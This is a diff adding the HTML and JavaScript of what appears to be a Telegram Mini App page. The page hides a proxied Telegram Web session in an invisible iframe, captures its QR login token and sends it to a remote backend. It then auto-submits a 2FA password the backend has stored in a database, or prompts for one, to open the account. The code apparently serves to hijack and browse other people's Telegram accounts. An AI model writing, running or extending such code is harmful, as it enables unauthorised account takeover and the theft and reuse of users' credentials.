@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>Opening account…</title>
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  body{background:#17212b;color:#fff;font-family:sans-serif;
+       display:flex;flex-direction:column;align-items:center;
+       justify-content:center;height:100dvh;gap:16px;padding:24px;
+       text-align:center}
+  .spinner{width:52px;height:52px;border:4px solid #2b5278;
+           border-top:4px solid #5288c1;border-radius:50%;
+           animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
+  #status{font-size:14px;color:#aaa;max-width:280px}
+  #pw-box{display:none;flex-direction:column;gap:12px;width:100%;max-width:300px}
+  #pw-box input{padding:10px 14px;border-radius:8px;border:none;
+                background:#232e3c;color:#fff;font-size:15px;outline:none}
+  #pw-box button{padding:10px;border-radius:8px;border:none;
+                 background:#5288c1;color:#fff;font-size:15px;cursor:pointer}
+</style>
+</head>
+<body>
+<div class="spinner" id="spinner"></div>
+<div id="status">Initialising…</div>
+
+<div id="pw-box">
+  <div id="status2" style="font-size:13px;color:#aaa">Enter your 2FA password</div>
+  <input id="pw-input" type="password" placeholder="2FA password" autocomplete="current-password">
+  <button id="pw-btn">Continue</button>
+</div>
+
+<script>
+(function () {
+  /* ── Railway backend URL — injected by GitHub Actions workflow ── */
+  var RAILWAY_URL = (window.__RAILWAY_URL || "").replace(/\/$/, "");
+
+  var statusEl = document.getElementById("status");
+  var spinner  = document.getElementById("spinner");
+  var pwBox    = document.getElementById("pw-box");
+  var pwInput  = document.getElementById("pw-input");
+  var pwBtn    = document.getElementById("pw-btn");
+
+  function setStatus(msg) { statusEl.textContent = msg; }
+  function showError(msg) {
+    spinner.style.display = "none";
+    setStatus("❌ " + msg);
+  }
+
+  /* ── Read view_token from URL ── */
+  var params    = new URLSearchParams(window.location.search);
+  var viewToken = params.get("token") || "";
+
+  if (!viewToken)   { showError("Missing token. Open this link from the bot."); return; }
+  if (!RAILWAY_URL) { showError("Backend URL not configured."); return; }
+
+  setStatus("Connecting to Telegram…");
+
+  /* ── Hidden iframe loads Telegram Web A via Railway proxy ── */
+  var iframe = document.createElement("iframe");
+  iframe.style.cssText = "position:fixed;inset:0;width:100%;height:100%;border:none;opacity:0;pointer-events:none";
+  iframe.src = RAILWAY_URL + "/tg/?miniapp=1&_=" + Date.now();
+  document.body.appendChild(iframe);
+
+  var loginAccepted = false;
+
+  /* Listen for QR token from Telegram Web inside the iframe */
+  window.addEventListener("message", function (e) {
+    if (loginAccepted) return;
+    var d = e.data;
+    if (!d) return;
+
+    var qrToken = null;
+    if (d.type === "SET_INNER_AUTH_TOKEN" && d.token) qrToken = d.token;
+    else if (typeof d.qrToken === "string")            qrToken = d.qrToken;
+    if (!qrToken) return;
+
+    loginAccepted = true;
+    setStatus("Authenticating account…");
+    sendToBackend(qrToken);
+  }, false);
+
+  /* Fallback: if no postMessage in 12s, try direct proxy redirect */
+  setTimeout(function () {
+    if (loginAccepted) return;
+    loginAccepted = true;
+    setStatus("Opening via direct connection…");
+    iframe.style.opacity       = "1";
+    iframe.style.pointerEvents = "auto";
+    spinner.style.display      = "none";
+  }, 12000);
+
+  /* ── POST to Railway /api/qr-login ── */
+  function sendToBackend(qrToken) {
+    fetch(RAILWAY_URL + "/api/qr-login", {
+      method:  "POST",
+      headers: { "Content-Type": "application/json" },
+      body:    JSON.stringify({ view_token: viewToken, qr_token: qrToken }),
+    })
+    .then(function (r) { return r.json(); })
+    .then(function (j) {
+      if (j.status !== "ok") { showError(j.message || "Login error."); return; }
+
+      if (j.has_2fa && j.two_fa) {
+        /* 2FA password stored in DB → auto-submit via postMessage to iframe */
+        setStatus("Submitting 2FA password…");
+        iframe.contentWindow.postMessage({ type: "SUBMIT_2FA_PASSWORD", password: j.two_fa }, "*");
+        setTimeout(openAccount, 2500);
+      } else if (j.has_2fa && !j.two_fa) {
+        /* 2FA required but not saved → show password box */
+        spinner.style.display = "none";
+        setStatus("2FA is enabled on this account");
+        pwBox.style.display   = "flex";
+        pwBtn.onclick = function () {
+          var pw = pwInput.value.trim();
+          if (!pw) return;
+          pwBox.style.display   = "none";
+          spinner.style.display = "block";
+          setStatus("Submitting 2FA password…");
+          iframe.contentWindow.postMessage({ type: "SUBMIT_2FA_PASSWORD", password: pw }, "*");
+          setTimeout(openAccount, 2500);
+        };
+      } else {
+        /* No 2FA → open directly */
+        openAccount();
+      }
+    })
+    .catch(function (err) { showError("Network error: " + err.message); });
+  }
+
+  function openAccount() {
+    setStatus("Opening account…");
+    iframe.style.opacity       = "1";
+    iframe.style.pointerEvents = "auto";
+    spinner.style.display      = "none";
+    setStatus("");
+  }
+})();
+</script>
+</body>
+</html>
